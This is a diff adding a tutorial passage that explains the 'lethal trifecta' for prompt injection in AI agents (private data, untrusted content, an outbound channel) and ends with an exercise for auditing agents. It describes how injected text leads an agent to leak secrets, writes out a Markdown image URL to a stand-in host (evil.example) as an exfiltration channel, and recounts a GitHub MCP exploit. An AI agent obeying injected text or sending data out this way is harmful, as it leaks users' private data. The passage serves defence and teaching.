@@ -1,0 +1,19 @@
+Not every injection is a disaster. An injected page that makes your agent write a silly summary wastes time; it does not steal anything. Willison's framing names exactly when injection turns into theft: the agent combines three capabilities [trifecta].
+
+1. **Access to private data.** It can read something you would not publish.
+2. **Exposure to untrusted content.** Text an attacker controls reaches its context.
+3. **A way to send data out.** It can make a request, send a message or otherwise move bytes somewhere the attacker can see.
+
+With all three, an attacker's text can tell the agent to read the secret and ship it. Remove any one leg and the chain breaks. The figure lets you toggle the legs for one agent.
+
+<Trifecta />
+
+In the starting state the agent reads your email and browses the web, but has no outbound channel. Injected text can still mislead it, but there is nowhere to send what it finds. Tick the third box and the same agent becomes exploitable.
+
+The third leg is the one people miss, because "sending data out" hides in ordinary features. Any tool that makes an HTTP request, loads an image or emits a link can carry data to an attacker: the secret goes into a URL's query string, and the request is the leak [trifecta]. A Markdown renderer that fetches `![](https://evil.example/?d=...)` is an outbound channel. So is opening a pull request on a public repo.
+
+MCP makes the combination easy to assemble by accident, because users mix tools from different servers [trifecta]. One reported exploit needed only a single server: a GitHub tool that could read public issues (untrusted), read private repos (private) and create PRs (outbound) covered all three legs at once [trifecta]. The same source lists reported exploits against many well-known products, including Microsoft 365 Copilot, GitLab Duo, ChatGPT, Amazon Q and Slack [trifecta].
+
+<Work>
+For every agent you ship, write the three legs down and mark which tools give each one. If one agent has all three, split it or cut a leg before you look at any filter.
+</Work>
